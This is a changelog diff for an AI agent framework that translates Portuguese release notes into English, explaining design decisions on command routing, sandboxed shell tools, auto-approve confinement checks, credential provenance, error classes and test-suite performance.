+- **`loopzero-agents/commands`: terminal command routing (M83).** `defineCommand` + `routeCommand`, with **longest prefix** and not first match: a terminal accepts `/model` and `/model-list`, and under first match whichever was registered first swallows the other (`/model-list` routes to `model` with the argument `-list`, and the report reads "my command stopped working", long after the registration order changed). Length is a property of the names; position is an accident of the array. Plain text is a **message**, not an unknown command (a terminal that answered "unknown command" to prose would be unusable); a leading `/` is an explicit claim, so the unknown one is an **error**, since sending `/moddel` to the model as prose hides a typo behind a plausible answer. Help rendering, aliases and completions are **not** included (Top-risk 1).
+- **`createShutdown` with a watchdog and distinguishable exit codes (M83).** A clean Ctrl-C (`130`), a cleanup that failed (`1`) and a watchdog that fired (`2`) are different events. Collapsing them into a single code makes a **stuck** cleanup indistinguishable from a user pressing Ctrl-C, and the hang reads as normal operation forever. A failing cleanup does not stop the following ones (otherwise a broken release leaks every resource registered after it), the timeout **names** what is still pending, and `run()` is idempotent: a second Ctrl-C during teardown does not start a second sequence over the same resources.
+- **`loopzero agent <name>` without a message enters interactive mode (M83).** Refusing was what left the routing primitive **without a production consumer** in this repo: a router exists to route what a user types over a session, and a command that takes one message and exits never types twice. It also made the first thing a new user runs (`loopzero agent chat`) fail with usage text, which reads as "this is broken" and not as "pass an argument". The interactive surface is **injected**: importing it here would make every `loopzero` installation load an Ink runtime because of a command most people pass a message to.
+- **ADR 0042: CLI argument parsing stays out of the framework.** A terminal router receives *a line a human typed in a session*; an `argv` parser receives the process launch and needs short/long flags, `--`, grouping, coercion, subcommands. They share the word "argument" and almost nothing else, and the domain already has `node:util`'s `parseArgs` and mature libraries (Rule 9). Recorded so the next consumer finds out **before** writing 470 LOC.
 
-- **`createMcpHealthSink()` em `loopzero-agents/mcp-health` (M82).** Um servidor MCP que falha ao listar degrada o agente **graciosamente** — a run continua sem aquelas tools. Degradar graciosamente está certo; degradar **invisivelmente** não: uma UI listando servidores configurados mostrava um como presente enquanto toda tool que ele provê havia sumido. O SDK emite `mcp_server_failed` como `RunEvent`, e nada transformava isso em estado. Duas decisões são **correções, não gosto**: limpar por turno (sem isso um servidor que falhou uma vez fica vermelho para sempre, e o operador aprende a ignorar o indicador — pior que não tê-lo) e deduplicar por nome (o SDK emite uma vez por servidor por run, mas um turno pode abranger retries, e uma lista que cresce por tentativa reporta "três servidores quebrados" para um).
-- **A união `RunEvent` cruza como **tipo** (M82).** Sem ela, o sink do consumidor lia o payload **estruturalmente** — duck-checking `type` e `serverName` — justamente para não fixar versão do SDK. Um sink fazendo isso está compensando uma superfície tipada que não o alcança, e a compensação para de funcionar em silêncio no dia em que um campo é renomeado. O risco declarado no milestone (fixar o consumidor numa versão) é respondido por duas coisas: cruza como **tipo** (zero bytes, nada obsoleto em runtime), e o membro é derivado por **discriminante** (`Extract<RunEvent, {type}>`), o que sobrevive a um rename da interface.
-- **`onWarn` do `loadMcpJson` deságua no mesmo canal (M82).** "servidor X ignorado" (config) e "servidor X falhou ao listar" (runtime) são a mesma pergunta para quem olha a UI: este servidor é usável? Dois canais significam que o operador confere um e perde o outro. Assimetria declarada em vez de escondida: avisos de config **sobrevivem** ao `startTurn`, porque são sobre o **arquivo** e seguem verdadeiros até ele mudar.
-- **A exclusão de `envPolicy` do `.mcp.json` documentada (M82).** O `loadMcpJson` lê um arquivo versionado por **allowlist**, e `envPolicy` não está nela — porque `envPolicy: 'all'` entrega o ambiente inteiro do host, incluindo `ANTHROPIC_API_KEY`, a um binário de terceiro. Um `.mcp.json` é um arquivo que qualquer pessoa com acesso de commit edita, e que um dev clona sem ler: aceitar dele uma decisão de postura do host significaria que um pull request poderia exfiltrar toda credencial da máquina com uma linha.
+- **`createMcpHealthSink()` in `loopzero-agents/mcp-health` (M82).** An MCP server that fails to list degrades the agent **gracefully**: the run continues without those tools. Degrading gracefully is right; degrading **invisibly** is not: a UI listing configured servers showed one as present while every tool it provides had vanished. The SDK emits `mcp_server_failed` as a `RunEvent`, and nothing turned that into state. Two decisions are **fixes, not taste**: clearing per turn (without it a server that failed once stays red forever, and the operator learns to ignore the indicator, which is worse than not having it) and deduplicating by name (the SDK emits once per server per run, but a turn can span retries, and a list that grows per attempt reports "three broken servers" for one).
+- **The `RunEvent` union crosses as a **type** (M82).** Without it, the consumer's sink read the payload **structurally** (duck-checking `type` and `serverName`) precisely to avoid pinning an SDK version. A sink doing that is compensating for a typed surface that does not reach it, and the compensation silently stops working the day a field is renamed. The risk declared in the milestone (pinning the consumer to a version) is answered by two things: it crosses as a **type** (zero bytes, nothing stale at runtime), and the member is derived by **discriminant** (`Extract<RunEvent, {type}>`), which survives a rename of the interface.
+- **`loadMcpJson`'s `onWarn` drains into the same channel (M82).** "server X ignored" (config) and "server X failed to list" (runtime) are the same question for whoever looks at the UI: is this server usable? Two channels mean the operator checks one and misses the other. A declared asymmetry instead of a hidden one: config warnings **survive** `startTurn`, because they are about the **file** and stay true until it changes.
+- **The exclusion of `envPolicy` from `.mcp.json` documented (M82).** `loadMcpJson` reads a versioned file through an **allowlist**, and `envPolicy` is not on it, because `envPolicy: 'all'` hands the host's entire environment, including `ANTHROPIC_API_KEY`, to a third-party binary. A `.mcp.json` is a file anyone with commit access edits, and that a dev clones without reading: accepting a host posture decision from it would mean a pull request could exfiltrate every credential on the machine with one line.
 
-- **`timeoutMs` + `DelegationTimeoutError` — cap de relógio não é o mesmo guard que cap de USD (M81).** `budget` é dinheiro, e uma delegação que **trava** queima relógio sem gastar um centavo — então o consumidor escreveu a própria corrida de timeout com o próprio erro tipado. Classe distinta de propósito: "você gastou seus dólares" e "você ficou sem tempo" pedem respostas diferentes, e quem não consegue distinguir reenvia justamente a que vai travar de novo. Este é marcado **retryable**; os de budget, não.
-- **`withEphemeralAgent(create, fn)` — disposal com dono (M81).** `delegate()` nunca cria agentes descartáveis, então todo site que cria escrevia acquire/dispose à mão — e os **dois** arquivos carregavam comentário de correção de bug sobre a semântica do `finally`. Semântica `Promise.allSettled`: o resultado do corpo — valor **ou** erro — é o que o chamador recebe, e um `dispose` que falha nunca o substitui. Um cleanup que estourasse sobre uma run bem-sucedida reportaria erro de teardown para trabalho que funcionou; sobre uma run que falhou, apagaria o diagnóstico que o chamador precisava.
-- **`delegateWithScoring` / `delegateBackground` aceitam uma porta `{ run(message) }` (M81).** Ambos recebiam um `SubAgentSpec` produzido pelo compilador de capability, então quem segura um `SubAgent` ou `Squad` do SDK não conseguia alimentá-los — e é exatamente por isso que o loop de scoring, a coisa de maior valor da camada, tinha **zero adoção** num produto que roda um passe explícito de review. Aditivo: o overload com `SubAgentSpec` permanece, e a discriminação é estrutural (presença de `run`).
-- **`listSubagentNames(cwd, options)` exportado ao lado de `discoverSubagents` (M81).** Um **seletor**, não um segundo leitor — a mesma relação que `loadSubagentDefinition` já tem, e cujo módulo diz por quê: *"um parser é o ponto inteiro"*. O que faltava não era a lógica, era o **alcance**: sem uma resposta em forma de nome para pegar, um produto escreve um segundo leitor sobre o mesmo diretório, e dois leitores de uma convenção discordam eventualmente — o sintoma é um comando listando um agente que o runtime não encontra.
+- **`timeoutMs` + `DelegationTimeoutError`: a wall-clock cap is not the same guard as a USD cap (M81).** `budget` is money, and a delegation that **hangs** burns wall-clock time without spending a cent, so the consumer wrote its own timeout race with its own typed error. A distinct class on purpose: "you spent your dollars" and "you ran out of time" call for different responses, and whoever cannot tell them apart resends exactly the one that will hang again. This one is marked **retryable**; the budget ones are not.
+- **`withEphemeralAgent(create, fn)`: disposal with an owner (M81).** `delegate()` never creates disposable agents, so every site that creates one wrote acquire/dispose by hand, and **both** files carried a bug-fix comment about `finally` semantics. `Promise.allSettled` semantics: the body's result (value **or** error) is what the caller receives, and a failing `dispose` never replaces it. A cleanup that blew up over a successful run would report a teardown error for work that succeeded; over a failed run, it would erase the diagnosis the caller needed.
+- **`delegateWithScoring` / `delegateBackground` accept a `{ run(message) }` port (M81).** Both took a `SubAgentSpec` produced by the capability compiler, so whoever holds an SDK `SubAgent` or `Squad` could not feed them, and that is exactly why the scoring loop, the most valuable thing in the layer, had **zero adoption** in a product that runs an explicit review pass. Additive: the `SubAgentSpec` overload stays, and the discrimination is structural (presence of `run`).
+- **`listSubagentNames(cwd, options)` exported next to `discoverSubagents` (M81).** A **selector**, not a second reader: the same relationship `loadSubagentDefinition` already has, and whose module says why: *"one parser is the whole point"*. What was missing was not the logic, it was the **reach**: without a name-shaped answer to grab, a product writes a second reader over the same directory, and two readers of one convention eventually disagree (the symptom is a command listing an agent the runtime cannot find).
 
-- **O framework passa a comer o próprio contrato de erros (M80).** `index.ts` re-exportava `loopzero-sdk/errors` inteiro — a base estava certa — mas **10 classes** em `packages/agents/src` estendiam `Error` puro, e `isTransientError` é definida sobre `LoopZeroAgentError`. Ou seja: as dez eram **invisíveis** para ela, e o único recurso do consumidor era o casamento de string que a regra proíbe (um regex sobre uma cadeia de `cause` de oito níveis). Todas reparentadas, com `code` estável e `isRetryable` **declarado** — um default seria uma política de retry que ninguém escolheu.
-- **Gate de CI que torna a correção um invariante (M80).** Um teste varre `packages/agents/src` procurando a **forma** `export class *Error extends Error`. Uma lista de classes conhecidas é uma lista que alguém esquece de atualizar — foi exatamente assim que as duas últimas passaram, e só foram corrigidas depois de um consumidor reportar. O scan pega a classe que ninguém lembrou de registrar, inclusive uma adicionada amanhã.
-- **A tabela de fronteira HTTP não continha nenhum erro de agente (M80).** Um `GuardrailViolationError` — lançado quando um guard de prompt-injection ou PII **bloqueia** — atravessava como HTTP 500, indistinguível de falha real de servidor, e middleware de retry reenviava a entrada bloqueada. Agora: `GuardrailViolationError → BAD_REQUEST`, `CostBudgetExceededError → TOO_MANY_REQUESTS`, `InProcessApprovalRequiredError → FORBIDDEN`. Nenhum dos três é "o servidor quebrou".
-- **`META_EXTRACTOR` para `GuardrailViolationError` (M80)** expondo `{ guardName, phase }`, para telemetria contar bloqueios por guard sem parsear mensagem — uma contagem derivada de texto quebra na primeira vez que alguém melhora a redação, e a melhoria parece inofensiva até o dashboard zerar. Lê os campos públicos da própria classe, e **não** o `metadata` do SDK: aquele tipo é de transporte de provider (`provider`, `endpoint`, `statusCode`, `retryAfter`), e um fato de domínio de agente não cabe nele.
-- **Teto de bundle do `loopzero-agents` sobe de 35 000 para 36 500 (M80).** Medido: reparentar as classes custou **751 bytes** (34 732 → 35 483), construindo o barrel com e sem a mudança. Esses bytes **são** o milestone — removê-los desfaz a correção. A alternativa considerada e rejeitada foi mover `capability/` para fora do barrel: ele está lá por decisão registrada no M56, e remanejar módulo alheio para caber num teto é pagar esta mudança com o design de outra.
+- **The framework now eats its own error contract (M80).** `index.ts` re-exported all of `loopzero-sdk/errors` (the base was right) but **10 classes** in `packages/agents/src` extended plain `Error`, and `isTransientError` is defined over `LoopZeroAgentError`. In other words: the ten were **invisible** to it, and the consumer's only recourse was the string matching the rule forbids (a regex over an eight-level `cause` chain). All reparented, with a stable `code` and a **declared** `isRetryable`; a default would be a retry policy nobody chose.
+- **A CI gate that turns the fix into an invariant (M80).** A test scans `packages/agents/src` for the **shape** `export class *Error extends Error`. A list of known classes is a list someone forgets to update; that is exactly how the last two got through, and they were only fixed after a consumer reported them. The scan catches the class nobody remembered to register, including one added tomorrow.
+- **The HTTP boundary table contained no agent error (M80).** A `GuardrailViolationError` (thrown when a prompt-injection or PII guard **blocks**) crossed as HTTP 500, indistinguishable from a real server failure, and retry middleware resent the blocked input. Now: `GuardrailViolationError → BAD_REQUEST`, `CostBudgetExceededError → TOO_MANY_REQUESTS`, `InProcessApprovalRequiredError → FORBIDDEN`. None of the three is "the server broke".
+- **`META_EXTRACTOR` for `GuardrailViolationError` (M80)** exposing `{ guardName, phase }`, so telemetry can count blocks per guard without parsing the message: a count derived from text breaks the first time someone improves the wording, and the improvement looks harmless until the dashboard drops to zero. It reads the class's own public fields, and **not** the SDK's `metadata`: that type is for provider transport (`provider`, `endpoint`, `statusCode`, `retryAfter`), and an agent domain fact does not fit in it.
+- **The `loopzero-agents` bundle ceiling rises from 35 000 to 36 500 (M80).** Measured: reparenting the classes cost **751 bytes** (34 732 → 35 483), building the barrel with and without the change. Those bytes **are** the milestone; removing them undoes the fix. The alternative considered and rejected was moving `capability/` out of the barrel: it is there by a decision recorded in M56, and rearranging someone else's module to fit under a ceiling is paying for this change with another one's design.
 
-- **`resolveCredential` público em `loopzero-agents/auth`, com proveniência (M79).** A metade difícil já estava suprida (device flow RFC 8628, refresh sob lock cross-process, persistência). Faltava a que todo consumidor encontra primeiro: *"dado um env, um home e um modelo, **qual** credencial eu uso, e **de onde** ela veio?"* — respondida **duas vezes** internamente e exposta nenhuma. A moldura "política do app" defende **quais** providers existem; não defende a cadeia de precedência, a checagem prefixo↔provider nem o registro de proveniência, que são mecanismo — e reter mecanismo é o que fez um consumidor escrever um parser de dotenv de 70 linhas para responder "shell ou `.env`?". Os descritores são **parâmetro**: é o que torna esta terceira função homônima distinguível no call site, e não por sorte.
-- **`SourceOrigin` como união estruturada (M79)** — `{kind:'env',varName}` | `{kind:'file',path}` | `{kind:'oauth',provider}`. O leitor de `.env` lê **só os nomes declarados**, nunca os valores: proveniência precisa do conjunto de nomes, e o valor em jogo é sempre o que já está em `env`, porque o loader resolveu interpolação, aspas e overrides muito antes. Re-derivá-lo seria uma segunda resposta divergente para uma pergunta já respondida. Uma linha comentada não reivindica proveniência; `export FOO=bar` reivindica.
-- **Checagem de consistência prefixo↔provider (M79).** Um modelo `openai/gpt-5` sem `OPENAI_API_KEY` falha com `ProviderPrefixMismatchError` em vez de cair para outro provider — o fallback silencioso manda a requisição para um modelo que o usuário não pediu, e cobra por ele. Um prefixo desconhecido (`meta-llama/llama-3`) **não** é lido como reivindicação de provider.
-- **O resolvedor de provider deixa de ser inalcançável (M79, ADR 0041).** `resolveProvider`/`registerProvider`/`ProviderDescriptor` saem de trás do `internal-api.ts`. A alternativa que o milestone oferecia — deletar `provider-resolver.ts` e tirar as URLs de vendor de `packages/` — foi medida e rejeitada: **o SDK não possui as baseUrl dos providers**, então os três endpoints teriam de migrar para a config de cada app, quebrando o `loopzero dev` zero-config. Trocar "um resolvedor inalcançável" por "todo app declara endpoints de vendor" não remove duplicação; transfere-a para fora do repositório, multiplicada.
+- **Public `resolveCredential` in `loopzero-agents/auth`, with provenance (M79).** The hard half was already supplied (RFC 8628 device flow, refresh under a cross-process lock, persistence). What was missing was the one every consumer runs into first: *"given an env, a home and a model, **which** credential do I use, and **where** did it come from?"*, answered **twice** internally and exposed nowhere. The "app policy" framing defends **which** providers exist; it does not defend the precedence chain, the prefix↔provider check or the provenance record, which are mechanism, and withholding mechanism is what made a consumer write a 70-line dotenv parser to answer "shell or `.env`?". The descriptors are a **parameter**: that is what makes this third same-named function distinguishable at the call site, and not by luck.
+- **`SourceOrigin` as a structured union (M79)**: `{kind:'env',varName}` | `{kind:'file',path}` | `{kind:'oauth',provider}`. The `.env` reader reads **only the declared names**, never the values: provenance needs the set of names, and the value in play is always the one already in `env`, because the loader resolved interpolation, quotes and overrides long before. Re-deriving it would be a second, divergent answer to a question already answered. A commented-out line does not claim provenance; `export FOO=bar` does.
+- **Prefix↔provider consistency check (M79).** An `openai/gpt-5` model without `OPENAI_API_KEY` fails with `ProviderPrefixMismatchError` instead of falling back to another provider: the silent fallback sends the request to a model the user did not ask for, and charges for it. An unknown prefix (`meta-llama/llama-3`) is **not** read as a provider claim.
+- **The provider resolver is no longer unreachable (M79, ADR 0041).** `resolveProvider`/`registerProvider`/`ProviderDescriptor` come out from behind `internal-api.ts`. The alternative the milestone offered (deleting `provider-resolver.ts` and removing vendor URLs from `packages/`) was measured and rejected: **the SDK does not own the providers' baseUrls**, so the three endpoints would have to move into each app's config, breaking zero-config `loopzero dev`. Swapping "an unreachable resolver" for "every app declares vendor endpoints" does not remove duplication; it moves it out of the repository, multiplied.
 
-- **`loopzero-agents/tool-scope` — amarre `{ projectRoot, writeRoot, sandbox }` uma vez (M78).** O framework embarcava os ingredientes (`createSandboxBackend`, `resolveSandboxPosture`) e nenhum **binder**. Medido no `loopzero-sdk-tools@0.26.1`: `projectRoot` é **obrigatório** em 11 factories, e `sandbox` é **opcional** em três — `createGitDiffTool`, `createGitStatusTool` e, a que importa, `createShellTool`. Um sandbox opcional numa factory de shell significa que um escopo montado sem ele produz um **shell não-confinado, sem erro e sem aviso**. Agora `sandbox` é obrigatório no tipo (`tests/type/tool-scope.test-d.ts` prova que omitir não compila) e irremovível em runtime: um override pode **substituir** o sandbox, mas um `undefined` cai de volta no escopo em vez de limpá-lo — porque `{ sandbox: maybeSandbox }` com variável indefinida é código comum, e honrá-lo desconfinaria um shell pela única porta que o sistema de tipos não fecha.
-- **`sandboxWritePolicy(mode, cwd)` ao lado de `resolveSandboxPosture` (M78).** Uma **projeção** do `writableRootsFor` do próprio SDK, nunca uma segunda fonte de verdade — produtos vinham re-derivando a política à mão. O mapeamento não é adivinhável, e por isso foi medido: `read-only → []`, `workspace-write → [cwd, /tmp]`, `danger-full-access → null`. **`null` significa irrestrito, não "sem escrita"** — ler ao contrário proibiria escritas exatamente onde tudo é permitido.
-- **Um modo fora da união falha alto em vez de adivinhar (M78).** Descoberto ao escrever o teste de tipo: para um modo inválido o `writableRootsFor` devolve `undefined`, que a própria assinatura (`readonly string[] | null`) não admite — e o código quebrava com `TypeError` em `.length`. Só um produto que leu o modo de config e fez cast chega lá, e é exatamente ele quem não pode receber um `TypeError` três frames abaixo.
+- **`loopzero-agents/tool-scope`: bind `{ projectRoot, writeRoot, sandbox }` once (M78).** The framework shipped the ingredients (`createSandboxBackend`, `resolveSandboxPosture`) and no **binder**. Measured on `loopzero-sdk-tools@0.26.1`: `projectRoot` is **required** in 11 factories, and `sandbox` is **optional** in three: `createGitDiffTool`, `createGitStatusTool` and, the one that matters, `createShellTool`. An optional sandbox in a shell factory means a scope assembled without it produces an **unconfined shell, with no error and no warning**. Now `sandbox` is required in the type (`tests/type/tool-scope.test-d.ts` proves that omitting it does not compile) and cannot be removed at runtime: an override can **replace** the sandbox, but an `undefined` falls back to the scope instead of clearing it, because `{ sandbox: maybeSandbox }` with an undefined variable is common code, and honoring it would unconfine a shell through the one door the type system does not close.
+- **`sandboxWritePolicy(mode, cwd)` next to `resolveSandboxPosture` (M78).** A **projection** of the SDK's own `writableRootsFor`, never a second source of truth; products had been re-deriving the policy by hand. The mapping cannot be guessed, which is why it was measured: `read-only → []`, `workspace-write → [cwd, /tmp]`, `danger-full-access → null`. **`null` means unrestricted, not "no writes"**: reading it the other way would forbid writes exactly where everything is allowed.
+- **A mode outside the union fails loudly instead of guessing (M78).** Found while writing the type test: for an invalid mode `writableRootsFor` returns `undefined`, which its own signature (`readonly string[] | null`) does not admit, and the code broke with a `TypeError` on `.length`. Only a product that read the mode from config and cast it gets there, and that is exactly the one that cannot receive a `TypeError` three frames down.
 
-- **`auto-approve` deixa de ser promessa e passa a exigir evidência (M77).** A decisão mais consequente que um agente de código toma — "rode comandos sem perguntar" — pedia um `reason: string`. Uma string é inverificável no seam: nada distinguia "confinado por bwrap, kernel-enforced" de "confia em mim". Por isso o consumidor implementava a recusa **duas vezes** (`shouldAutoApprove` na TUI e `resolveHeadlessApproval` no headless), com a mesma regra nos dois lados — posture ausente conta como não confinado. Uma regra de segurança duplicada em dois call sites é uma regra que um dia discorda de si mesma. Agora a variante carrega `confinedBy: SandboxPosture`, a própria resposta honesta do SDK para "estou kernel-enforced agora?", e `applyPosture` **recusa** quando `enforced === false` — citando o `detail`, porque "não confinado" manda o operador caçar e "bwrap unavailable: no user namespaces" manda ele ao conserto. Mudança **breaking** por design: quem não consegue provar confinamento não deveria estar em auto-approve.
-- **`loopzero-agents/ask` — o canal que faltava para o agente perguntar (M77).** "Pausar o turno para um humano" só existia para aprovação de tool. O caso irmão — o agente **pergunta** algo no meio do turno — tinha tool e não tinha canal: `createQuestionTool` aceita um `askUser` (e prefere `ctx.context.askUser`), e nada nesta camada jamais fornecia um. Uma tool que não alcança um humano é uma tool que estoura o timeout cinco minutos depois, sem diagnóstico. `AskBridge` é modelado no `ApprovalRegistry` que já resolvia o mesmo problema para aprovações — chave por thread, recusa tipada de segunda pergunta e de segundo listener, e `abandon()` que **rejeita** a promessa capturada (o bug que travava o turno até o timeout do builtin).
-- **Ledger de pendências como primitiva de cliente (M77).** A busca do lado do framework é stateless: `list()` responde "o que está pendente agora" e nada lembra o que uma superfície já mostrou ou já respondeu. Daí caíam dois defeitos — o card dispensado voltava, e uma segunda resposta era enviada para uma aprovação já respondida. Memória é da superfície; fazer o registry lembrar o que cada cliente viu colocaria estado por-cliente dentro de uma primitiva de processo.
+- **`auto-approve` is no longer a promise and now requires evidence (M77).** The most consequential decision a coding agent makes ("run commands without asking") took a `reason: string`. A string is unverifiable at the seam: nothing told "confined by bwrap, kernel-enforced" apart from "trust me". That is why the consumer implemented the refusal **twice** (`shouldAutoApprove` in the TUI and `resolveHeadlessApproval` in headless), with the same rule on both sides: a missing posture counts as unconfined. A security rule duplicated across two call sites is a rule that will one day disagree with itself. Now the variant carries `confinedBy: SandboxPosture`, the SDK's own honest answer to "am I kernel-enforced right now?", and `applyPosture` **refuses** when `enforced === false`, citing the `detail`, because "not confined" sends the operator hunting and "bwrap unavailable: no user namespaces" sends them to the fix. A **breaking** change by design: whoever cannot prove confinement should not be on auto-approve.
+- **`loopzero-agents/ask`: the missing channel for the agent to ask (M77).** "Pause the turn for a human" only existed for tool approval. The sibling case (the agent **asks** something mid-turn) had a tool and no channel: `createQuestionTool` accepts an `askUser` (and prefers `ctx.context.askUser`), and nothing in this layer ever provided one. A tool that cannot reach a human is a tool that times out five minutes later, with no diagnosis. `AskBridge` is modeled on the `ApprovalRegistry` that already solved the same problem for approvals: keyed by thread, typed refusal of a second question and of a second listener, and an `abandon()` that **rejects** the captured promise (the bug that hung the turn until the builtin's timeout).
+- **Pending-items ledger as a client primitive (M77).** The framework-side lookup is stateless: `list()` answers "what is pending now" and nothing remembers what a surface has already shown or answered. Two defects fell out of that: a dismissed card came back, and a second answer was sent for an approval already answered. Memory belongs to the surface; making the registry remember what each client saw would put per-client state inside a process primitive.
 
-- **`loadCustomCommands` — o buraco na convenção `.loopzero/` (M76).** Isto era pior que uma feature ausente: o framework **é dono** da convenção `.loopzero/` e já carrega `skills/`, `agents/` e `hooks.json` de lá. `commands/` — o único diretório que toda superfície de agente voltada a produto quer — não tinha loader nenhum. O consumidor escreveu varredura de markdown com frontmatter **contra o diretório do próprio framework**: reimplementando a leitura de uma convenção que o framework define.
+- **`loadCustomCommands`: the hole in the `.loopzero/` convention (M76).** This was worse than a missing feature: the framework **owns** the `.loopzero/` convention and already loads `skills/`, `agents/` and `hooks.json` from it. `commands/`, the one directory every product-facing agent surface wants, had no loader at all. The consumer wrote a markdown-with-frontmatter scan **against the framework's own directory**: reimplementing the reading of a convention the framework defines.
 
-  Uma convenção com buraco é pior que nenhuma convenção. Ela ensina o leitor que `.loopzero/` é do framework, e então o obriga a escrever o loader dele mesmo para um subdiretório — e esse loader inevitavelmente discorda do nosso sobre frontmatter, precedência e confiança.
+  A convention with a hole is worse than no convention. It teaches the reader that `.loopzero/` belongs to the framework, and then forces them to write their own loader for one subdirectory, and that loader inevitably disagrees with ours about frontmatter, precedence and trust.
 
-  **Precedência é projeto sobre usuário**, explícita e testada: um repositório que traz um comando `review` quer dizer o `review` **dele**, e deixar o genérico do operador ganhar tornaria a configuração do próprio repositório a afirmação mais fraca. O override é **reportado** — quem tem um comando que parou de funcionar precisa saber que foi sobrescrito, não concluir que quebrou.
+  **Precedence is project over user**, explicit and tested: a repository that ships a `review` command means **its own** `review`, and letting the operator's generic one win would make the repository's own configuration the weakest claim. The override is **reported**: whoever has a command that stopped working needs to know it was overridden, not conclude it broke.
 
-  **Comando de projeto exige diretório confiável** — a mesma decisão do M68. Um comando é um prompt que roda em nome do usuário, e para um agente apontado a um repositório recém-clonado o diretório de trabalho é conteúdo que o usuário não leu. Comandos de usuário sob `~/.loopzero/commands/` não têm gate: é a máquina do operador.
+  **A project command requires a trusted directory**, the same decision as M68. A command is a prompt that runs on the user's behalf, and for an agent pointed at a freshly cloned repository the working directory is content the user has not read. User commands under `~/.loopzero/commands/` have no gate: it is the operator's machine.
 
-  **O loader avisa; não decide.** Quando um comando customizado sombreia um builtin, o nome volta em `shadowedBuiltins` e o comando **continua sendo devolvido** — quem resolve é o roteador do produto, a única camada que sabe o que os builtins dela fazem. Um loader que descartasse silenciosamente tomaria essa decisão de forma invisível, em nome de um produto que ele não enxerga.
+  **The loader warns; it does not decide.** When a custom command shadows a builtin, the name comes back in `shadowedBuiltins` and the command **is still returned**: the product's router resolves it, the only layer that knows what its builtins do. A loader that silently discarded it would make that decision invisibly, on behalf of a product it cannot see.
 
-  Documentado na **mesma página** que descreve `skills/` e `agents/`, com a tabela das três convenções e o gate de confiança de cada uma — que era o ponto do milestone.
+  Documented on the **same page** that describes `skills/` and `agents/`, with the table of the three conventions and each one's trust gate, which was the point of the milestone.
 
 ### Changed
 
-- **A suíte rodava 759 arquivos em série por causa de 22.** `fileParallelism: false` estava no topo do `vitest.config.ts`. A justificativa é real — testes de integração sobem `loopzero dev`/`loopzero build` e disputam portas — mas foi medida com **411 testes**; hoje são ~6000, numa máquina de 12 núcleos executando um arquivo por vez. Medido, mesmos 434 arquivos e as mesmas 3477 asserções, verdes dos dois lados: **235,5 s em série contra 30,1 s em paralelo**. A serialização passa a valer só para o projeto `root-serial` (integration + smoke), que é a garantia para a qual foi escrita. Suíte completa: **358 s**, 784 arquivos, 5964 testes, exit 0.
-- **`pnpm lint` passou a usar cache: 352 s → 13 s em execuções repetidas.** `--cache` com `--cache-strategy content` (um `git switch` reescreve mtimes sem mudar um byte, e a estratégia padrão re-analisaria o repositório inteiro à toa), um arquivo por grupo, e o diretório de cache **chaveado por hash do `eslint.config.js`** — sem isso o cache do ESLint acompanha os arquivos e não a configuração, e uma regra recém-apertada reporta verde sobre arquivos intocados. O resumo do gate também imprimia `undefined` no nome do grupo (`r.group` onde o campo é `r.grupo`).
-- **Trava anti-vacuidade para a divisão de projetos do vitest** (`tests/unit/vitest-projects-cover-every-test.test.ts`). Trocar um glob por uma enumeração de diretórios falha por **omissão**: criar `tests/e2e/` e ele simplesmente nunca roda — sem erro, só um gate menor com o mesmo nome. A trava exige que todo arquivo sob `tests/` seja reivindicado por **exatamente um** projeto, e pegou três defeitos da própria divisão antes de ela ser commitada: 550 arquivos rodando em dois projetos (783 arquivos viraram 1357, com o run reportando mais testes verdes do que existem), um arquivo órfão em `tests/`, e 22 `.test-d.ts` type-checados duas vezes.
-- **O split de frontmatter virou peça compartilhada (M76).** O loader de instruções (M74) e o de comandos precisam da **mesma** resposta para a mesma pergunta — onde a metadata termina e o conteúdo começa, e o que fazer quando a cerca não fecha. Isso é um pedaço de conhecimento (`G12`), não duas funções parecidas. O que **não** é compartilhado é quais chaves cada um lê: `paths:` importa para instruções e `description:` para comandos, e fundir as duas construiria um vocabulário que nenhum dos dois pediu.
+- **The suite ran 759 files serially because of 22.** `fileParallelism: false` sat at the top of `vitest.config.ts`. The justification is real (integration tests start `loopzero dev`/`loopzero build` and compete for ports) but it was measured with **411 tests**; today there are ~6000, on a 12-core machine running one file at a time. Measured, same 434 files and same 3477 assertions, green on both sides: **235,5 s serial against 30,1 s parallel**. Serialization now applies only to the `root-serial` project (integration + smoke), which is the guarantee it was written for. Full suite: **358 s**, 784 files, 5964 tests, exit 0.
+- **`pnpm lint` now uses a cache: 352 s → 13 s on repeated runs.** `--cache` with `--cache-strategy content` (a `git switch` rewrites mtimes without changing a byte, and the default strategy would re-analyze the whole repository for nothing), one file per group, and the cache directory **keyed by a hash of `eslint.config.js`**; without that, ESLint's cache tracks the files and not the configuration, and a newly tightened rule reports green on untouched files. The gate summary also printed `undefined` for the group name (`r.group` where the field is `r.grupo`).
+- **Anti-vacuity lock for the vitest project split** (`tests/unit/vitest-projects-cover-every-test.test.ts`). Swapping a glob for an enumeration of directories fails by **omission**: create `tests/e2e/` and it simply never runs, with no error, just a smaller gate under the same name. The lock requires every file under `tests/` to be claimed by **exactly one** project, and it caught three defects in the split itself before it was committed: 550 files running in two projects (783 files became 1357, with the run reporting more green tests than exist), an orphan file in `tests/`, and 22 `.test-d.ts` type-checked twice.
+- **The frontmatter split became a shared piece (M76).** The instruction loader (M74) and the command loader need the **same** answer to the same question: where the metadata ends and the content begins, and what to do when the fence does not close. That is one piece of knowledge (`G12`), not two similar functions. What is **not** shared is which keys each one reads: `paths:` matters for instructions and `description:` for commands, and merging the two would build a vocabulary neither asked for.
 
-- **Motor de hooks: spec, runner, fingerprint e budgets (M75).** O framework publicava um seam bem tipado (`HookHandlers`, 8 eventos, `pre_tool_call` como único veto) e parava ali. Todo o caminho entre *"o usuário escreveu um comando num arquivo de config"* e *"esse comando roda, limitado, confiável, e a saída dele volta com segurança para o modelo"* era do consumidor — **828 LOC importando um único símbolo** do framework.
+- **Hook engine: spec, runner, fingerprint and budgets (M75).** The framework published a well-typed seam (`HookHandlers`, 8 events, `pre_tool_call` as the only veto) and stopped there. The whole path between *"the user wrote a command in a config file"* and *"that command runs, bounded, trusted, and its output comes back safely to the model"* belonged to the consumer: **828 LOC importing a single symbol** from the framework.
 
-  **Negação é o default, e não é formalidade.** Este módulo faz o framework executar **comando arbitrário do usuário**. Duas portas ficam na frente, ambas fail-closed: `trusted` (a decisão de diretório do M68/M73) e `approved` (o conjunto de fingerprints). O `approved` é argumento **obrigatório**, não opcional com default permissivo — uma porta opcional é uma porta que alguém esquece, e esquecer esta roda o shell de um estranho.
